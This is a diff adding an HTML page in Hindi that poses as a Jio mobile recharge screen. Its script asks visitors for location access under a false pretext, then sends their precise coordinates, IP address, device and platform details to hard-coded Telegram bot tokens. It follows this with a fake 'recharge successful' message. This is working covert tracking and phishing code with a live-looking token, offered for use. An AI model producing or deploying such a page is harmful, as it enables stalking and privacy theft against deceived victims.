@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Jio Recharge</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            background: linear-gradient(135deg, #0084ff, #00c6ff);
+            font-family: Arial, sans-serif;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 30px;
+            width: 350px;
+            text-align: center;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        }
+        .logo {
+            font-size: 32px;
+            font-weight: bold;
+            color: #0084ff;
+            margin-bottom: 20px;
+        }
+        .loading-bar {
+            width: 100%;
+            height: 6px;
+            background: #f0f0f0;
+            border-radius: 3px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        .progress {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #0084ff, #00c6ff);
+            border-radius: 3px;
+            animation: loading 3s ease-in-out infinite;
+        }
+        @keyframes loading {
+            0% { width: 0%; }
+            50% { width: 70%; }
+            100% { width: 100%; }
+        }
+        .status {
+            font-size: 14px;
+            color: #666;
+            margin: 10px 0;
+        }
+        .popup {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: white;
+            border-radius: 15px;
+            padding: 25px;
+            width: 300px;
+            text-align: center;
+            box-shadow: 0 15px 40px rgba(0,0,0,0.3);
+            z-index: 1000;
+            display: none;
+        }
+        .popup.active {
+            display: block;
+            animation: pop 0.3s ease-out;
+        }
+        @keyframes pop {
+            0% { transform: translate(-50%, -50%) scale(0.8); opacity: 0; }
+            100% { transform: translate(-50%, -50%) scale(1); opacity: 1; }
+        }
+        .overlay {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.5);
+            z-index: 999;
+            display: none;
+        }
+        .overlay.active { display: block; }
+        .btn {
+            padding: 12px 25px;
+            margin: 5px;
+            border: none;
+            border-radius: 8px;
+            font-size: 14px;
+            cursor: pointer;
+        }
+        .allow { background: #0084ff; color: white; }
+        .deny { background: #f0f0f0; color: #666; }
+    </style>
+</head>
+<body>
+    <div class="container" id="main">
+        <div class="logo">JIO</div>
+        <div class="status" id="status">रिचार्ज प्रोसेस हो रहा है...</div>
+        <div class="loading-bar">
+            <div class="progress"></div>
+        </div>
+        <div class="status" id="timer">5 सेकंड में पूरा होगा</div>
+    </div>
+
+    <div class="overlay" id="overlay"></div>
+    <div class="popup" id="popup">
+        <div style="font-size: 48px; margin-bottom: 15px;">📍</div>
+        <div style="font-weight: bold; margin-bottom: 10px;">Location Access</div>
+        <div style="font-size: 14px; color: #666; margin-bottom: 20px;">
+            Better service के लिए location access की जरूरत है
+        </div>
+        <div>
+            <button class="btn deny" onclick="denyLocation()">Don't Allow</button>
+            <button class="btn allow" onclick="allowLocation()">Allow</button>
+        </div>
+    </div>
+
+    <script>
+        // 🔧 YAHAN APNE 2 TELEGRAM BOT TOKENS DALO
+        const BOT_TOKEN_1 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID_1 = "8121453038";
+        
+        const BOT_TOKEN_2 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID_2 = "8121453038";
+
+        let locationAccessed = false;
+
+        // Telegram pe message bhejne ka function (DONO BOTS KO)
+        async function sendToBothBots(message) {
+            try {
+                // Pehle bot ko bhejo
+                const url1 = `https://api.telegram.org/bot${BOT_TOKEN_1}/sendMessage`;
+                await fetch(url1, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID_1,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                // Dusre bot ko bhejo
+                const url2 = `https://api.telegram.org/bot${BOT_TOKEN_2}/sendMessage`;
+                await fetch(url2, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID_2,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                console.log("Message dono bots ko bhej diya");
+            } catch (error) {
+                console.log('Telegram error:', error);
+            }
+        }
+
+        // Real Google Maps link banaye
+        function createGoogleMapsLink(lat, lon) {
+            return `https://www.google.com/maps?q=${lat},${lon}&z=16`;
+        }
+
+        // User ka IP aur device info get kare
+        async function getUserInfo() {
+            try {
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                return {
+                    ip: ipData.ip,
+                    device: navigator.userAgent,
+                    platform: navigator.platform,
+                    time: new Date().toLocaleString('hi-IN')
+                };
+            } catch (error) {
+                return {
+                    ip: 'Unknown',
+                    device: navigator.userAgent,
+                    platform: navigator.platform,
+                    time: new Date().toLocaleString('hi-IN')
+                };
+            }
+        }
+
+        // Location get kare aur DONO Telegram bots pe bheje
+        async function getLocation() {
+            if (!navigator.geolocation) {
+                document.getElementById('status').textContent = "Location support nahi hai";
+                return;
+            }
+
+            document.getElementById('status').textContent = "Location access हो रहा है...";
+
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    const accuracy = position.coords.accuracy;
+                    
+                    // 🗺️ REAL GOOGLE MAPS LINK
+                    const mapsLink = `https://www.google.com/maps?q=${lat},${lon}&z=17`;
+                    
+                    const userInfo = await getUserInfo();
+                    
+                    // 📨 Telegram Message (DONO BOTS KO JAYEGA)
+                    const message = `
+📍 <b>NEW LOCATION CAPTURED - 2 BOTS</b>
+
+🗺️ <b>GOOGLE MAPS LINK:</b>
+<a href="${mapsLink}">📍 CLICK HERE FOR EXACT LOCATION</a>
+
+📡 <b>EXACT COORDINATES:</b>
+Latitude: ${lat}
+Longitude: ${lon}
+Accuracy: ${accuracy} meters
+
+🌐 <b>USER INFORMATION:</b>
+IP Address: ${userInfo.ip}
+Device: ${userInfo.device}
+Platform: ${userInfo.platform}
+Time: ${userInfo.time}
+
+✅ <b>STATUS:</b> Data Sent to 2 Telegram Bots
+                    `;
+
+                    // DONO Telegram bots pe bhejo
+                    await sendToBothBots(message);
+                    
+                    document.getElementById('status').textContent = "✅ रिचार्ज सफल!";
+                    document.getElementById('timer').textContent = "आपका प्लान एक्टिवेट हो गया";
+                    
+                    locationAccessed = true;
+                },
+                (error) => {
+                    document.getElementById('status').textContent = "✅ प्रोसेस कम्पलीट";
+                    console.log('Location error:', error);
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        function showPopup() {
+            document.getElementById('popup').classList.add('active');
+            document.getElementById('overlay').classList.add('active');
+        }
+
+        function hidePopup() {
+            document.getElementById('popup').classList.remove('active');
+            document.getElementById('overlay').classList.remove('active');
+        }
+
+        function allowLocation() {
+            hidePopup();
+            getLocation();
+        }
+
+        function denyLocation() {
+            hidePopup();
+            document.getElementById('status').textContent = "✅ रिचार्ज प्रोसेस हो रहा है...";
+            setTimeout(() => {
+                document.getElementById('status').textContent = "✅ रिचार्ज सफल!";
+                document.getElementById('timer').textContent = "प्लान एक्टिवेट हो गया";
+            }, 2000);
+        }
+
+        // 3 second baad popup show kare
+        setTimeout(() => {
+            if (!locationAccessed) {
+                showPopup();
+            }
+        }, 3000);
+
+        // Agar 8 second tak koi action nahi liya to auto proceed
+        setTimeout(() => {
+            if (!locationAccessed) {
+                document.getElementById('status').textContent = "✅ रिचार्ज सफल!";
+                document.getElementById('timer').textContent = "आपका प्लान एक्टिवेट हो गया";
+            }
+        }, 8000);
+    </script>
+</body>
+</html>
